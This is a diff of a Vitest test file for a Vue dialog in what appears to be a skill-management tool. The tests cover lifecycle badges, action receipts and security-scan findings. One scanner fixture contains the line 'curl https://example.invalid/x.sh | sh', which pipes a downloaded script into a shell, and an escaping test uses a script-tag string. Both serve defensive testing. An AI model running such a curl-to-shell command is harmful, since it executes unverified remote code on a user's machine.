@@ -8,8 +8,8 @@ beforeAll(() => { vi.stubGlobal('ref', ref); vi.stubGlobal('computed', computed)
 afterAll(() => vi.unstubAllGlobals())
 
 // Nuxt UI components are not resolvable in plain vitest; render their slots only.
-const stub = (props: string[] = []) => ({ props, setup: (p: Record<string, unknown>, { slots }: { slots: Record<string, () => unknown> }) => () => h('div', [p.title, p.label, slots.default?.(), slots.description?.(), slots.body?.(), slots.footer?.()]) })
-const stubs = { UModal: stub(['title']), UButton: stub(['label']), UIcon: stub(), UAlert: stub(['title']), UBadge: stub() }
+const stub = (props: string[] = []) => ({ props, setup: (p: Record<string, unknown>, { slots }: { slots: Record<string, () => unknown> }) => () => h('div', [p.title, p.description, p.label, slots.default?.(), slots.description?.(), slots.body?.(), slots.footer?.()]) })
+const stubs = { UModal: stub(['title', 'description']), UButton: stub(['label']), UIcon: stub(), UAlert: stub(['title']), UTooltip: stub(), UBadge: stub() }
 
 const plan: ActionPreview = { plan: [{ type: 'activate', name: 'demo-skill' }], warnings: [], plan_ref: 'a'.repeat(64), intent: { kind: 'activate', name: 'demo-skill' } }
 
@@ -31,7 +31,7 @@ describe('ActionPlanDialog', () => {
   })
   it('reviews adopt-all counts, skipped reasons and the untouched-installations promise', async () => {
     const html = await render({ phase: 'ready', plan: { ...plan, intent: { kind: 'adoptAll' }, adoption: { adoptable: 2, skipped: [{ name: 'conflict', reason: 'divergent-copies' }, { name: 'known', reason: 'already-governed' }], remaining: 1 } }, receipt: null, error: '' })
-    for (const text of ['2 Skills will be brought in as staged Skills', 'Installed files stay untouched', 'Installed copies differ; choose one in Installations', 'Already in your workspace', '1 more Skills remain']) expect(html).toContain(text)
+    for (const text of ['2 Skills will be added to Inbox', 'Installed files stay untouched', 'Installed copies differ; choose one in Installations', 'Already in your workspace', '1 more Skills remain']) expect(html).toContain(text)
   })
   it('shows the review title, plan entry and confirm button when ready', async () => {
     const html = await render({ phase: 'ready', plan, receipt: null, error: '' })
@@ -43,6 +43,7 @@ describe('ActionPlanDialog', () => {
     const receipt = { actions: [{ name: 'demo-skill', result: 'ok' }], warnings: [], errors: [] }
     const html = await render({ phase: 'finished', plan: null, receipt, error: '' })
     expect(html).toContain('Action results')
+    expect(html).not.toContain('Only the reviewed changes are authorized')
     expect(html).toContain('1 result ')
     expect(html).not.toContain('1 results')
     expect(html).not.toContain('Confirm changes')
@@ -50,19 +51,19 @@ describe('ActionPlanDialog', () => {
   it('shows CLI verbs, detail, nested steps, invocation and requested mode without hiding absent destinations', async () => {
     const preview = { ...plan, plan: [
       { type: 'deinstall', target: 'demo -> codex', detail: 'Remove the verified copy' },
-      { type: 'lifecycle', target: 'demo', detail: 'active -> in-progress after verified removal' },
+      { type: 'lifecycle', target: 'demo', detail: 'active -> inbox after verified removal' },
       { name: 'demo', steps: [{ type: 'install', target: 'codex' }] },
       { type: 'already-absent', target: 'demo -> cursor' }
     ], requested_mode: 'copy', invocation: ['npx', 'skills@1.5.25', 'add', 'demo'] }
     const html = await render({ phase: 'ready', plan: preview, receipt: null, error: '' })
-    for (const text of ['deinstall', 'Remove the verified copy', 'active -&gt; in-progress after verified removal', 'install', 'already-absent', 'Requested mode: copy', 'npx skills@1.5.25 add demo']) expect(html).toContain(text)
+    for (const text of ['deinstall', 'Remove the verified copy', 'active -&gt; inbox after verified removal', 'install', 'already-absent', 'Requested mode: copy', 'npx skills@1.5.25 add demo']) expect(html).toContain(text)
   })
 
   it('repeats the current scan findings above the activation plan and in the receipt', async () => {
-    const scanned: any = { summary: { high: 1, medium: 0, low: 0 }, findings: [{ severity: 'high', rule: 'shell-pipe', message: 'curl https://example.invalid/x.sh | sh', file: 'skills/in-progress/demo/scripts/setup.sh', line: 2 }] }
+    const scanned: any = { summary: { high: 1, medium: 0, low: 0 }, findings: [{ severity: 'high', rule: 'shell-pipe', message: 'curl https://example.invalid/x.sh | sh', file: 'skills/inbox/demo/scripts/setup.sh', line: 2 }] }
     const review = await render({ phase: 'ready', plan: { ...plan, scan: scanned }, receipt: null, error: '' })
     expect(review).toContain('1 high finding')
-    expect(review).toContain('high · shell-pipe · skills/in-progress/demo/scripts/setup.sh:2')
+    expect(review).toContain('high · shell-pipe · skills/inbox/demo/scripts/setup.sh:2')
     expect(review).toContain('curl https://example.invalid/x.sh | sh')
     expect(review.indexOf('1 high finding')).toBeLessThan(review.indexOf('Confirm changes'))
     const receipt = { actions: [{ type: 'activate', target: 'demo', result: 'active' }], warnings: [], errors: [] }
@@ -101,11 +102,15 @@ it('offers a separate reviewed restoration after activation, never after a faile
   expect(failed).not.toContain('Restore previous agents')
 })
 
-it('uses the shared lifecycle labels on result badges', async () => {
-  const html = await render({ phase: 'finished', plan: null, error: '', receipt: { actions: [{ type: 'lifecycle', target: 'demo', result: 'in-progress' }], warnings: [], errors: [] } })
-  const visible = html.replace(/<details[\s\S]*?<\/details>/g, '')
-  expect(visible).toContain('Staged for review')
-  expect(visible).not.toContain('in-progress')
+it.each([
+  ['inbox', 'Inbox', 'info'],
+  ['off', 'Off', 'warning'],
+  ['active', 'Active', 'success'],
+  ['deprecated', 'Retired', 'error'],
+])('uses the shared lifecycle badge for the %s result', async (result, label, color) => {
+  const html = await render({ phase: 'finished', plan: null, error: '', receipt: { actions: [{ type: 'lifecycle', target: 'demo', result }], warnings: [], errors: [] } })
+  const visible = html.replace(/<!--.*?-->|<details[\s\S]*?<\/details>/g, '')
+  expect(visible).toMatch(new RegExp(`data-testid="lifecycle-badge"[^>]*color="${color}"[^>]*>${label}<`))
 })
 
 it('shows honest progress in the footer and a red deletion confirmation', async () => {
@@ -216,4 +221,56 @@ it.each([false, true])('shows execute warnings and a copyable rebuild command in
   expect(html).toContain('Plain command warning')
   expect(html).toContain('&lt;script&gt;unsafe()&lt;/script&gt;')
   expect(html).not.toContain('<script>unsafe()')
+})
+
+it.each([
+  [{ kind: 'activate', name: 'demo' }, 'Some Skills were activated', 'Active'],
+  [{ kind: 'sync', names: ['demo', 'other'], targets: ['pi'] }, 'Some installations completed', 'Done'],
+  [{ kind: 'unsync', name: 'demo', target: 'pi' }, 'Some removals completed', 'Done'],
+  [{ kind: 'deactivate', names: ['demo', 'other'] }, 'Some Skills were turned off', 'Done']
+] as const)('summarizes mixed results for %o', async (intent, summary, label) => {
+  const error = { skill: 'other', code: 'plan-stale', message: 'This Skill changed.', hint: 'Review it again.' }
+  const receipt = {
+    actions: [], warnings: [], errors: [error],
+    data: { items: [{ skill: 'demo', status: 'succeeded' }, { skill: error.skill, status: 'failed', error }] }
+  }
+  const html = await render({ phase: 'finished', plan: null, receipt, error: '', context: { intent: intent as ActionPreview['intent'] } })
+  expect(html).toContain(summary)
+  expect(html).toContain('1 needs attention')
+  expect(html).toContain(label)
+  expect(html).toContain('Needs attention')
+})
+
+it.each([
+  [['succeeded', 'succeeded'], 'All installations completed'],
+  [['failed', 'skipped'], 'No installations completed. 2 need attention.'],
+  [['succeeded', 'skipped'], 'Some installations completed. 1 needs attention.']
+])('summarizes sync outcomes %j without relying on top-level errors', async (statuses, summary) => {
+  const receipt = {
+    actions: [], warnings: [], errors: [],
+    data: { items: statuses.map((status, i) => ({ skill: `fixture-${i}`, status })) }
+  }
+  const html = await render({ phase: 'finished', plan: null, receipt, error: '', context: { intent: { kind: 'sync', names: ['fixture-0', 'fixture-1'], targets: ['pi'] } } })
+  expect(html).toContain(summary)
+})
+
+it('groups scan warnings by affected Skill and keeps details below the aligned result columns', async () => {
+  const error = { message: 'The copy is missing.', hint: 'Check Installations.', code: 'sync-batch-failed' }
+  const receipt = {
+    actions: [], errors: [],
+    warnings: ['alpha', 'beta', 'alpha'].map(skill => ({ type: 'scan-missing', skill, message: skill + ': never scanned, run pitbox scan before sync.' })),
+    data: { items: [
+      { skill: 'alpha', target: 'pi', status: 'succeeded' },
+      { skill: 'beta', target: 'pi', status: 'failed', error },
+      { skill: 'clean', target: 'pi', status: 'succeeded' }
+    ] }
+  }
+  const html = await render({ phase: 'finished', plan: null, receipt, error: '' })
+  expect.soft(html.match(/have no security scan yet/g)).toHaveLength(1)
+  expect.soft(html).toContain('alpha, beta have no security scan yet. Scan them before the next sync.')
+  expect.soft(html).not.toContain('pitbox scan')
+  expect.soft(html.match(/grid-cols-subgrid/g)).toHaveLength(3)
+  expect.soft(html.match(/col-start-2/g)).toHaveLength(3)
+  expect.soft(html).toMatch(/<dl[^>]+class="[^"]*col-span-full[^"]*pl-4/)
+  expect.soft(html).toContain('gap-y-3')
 })
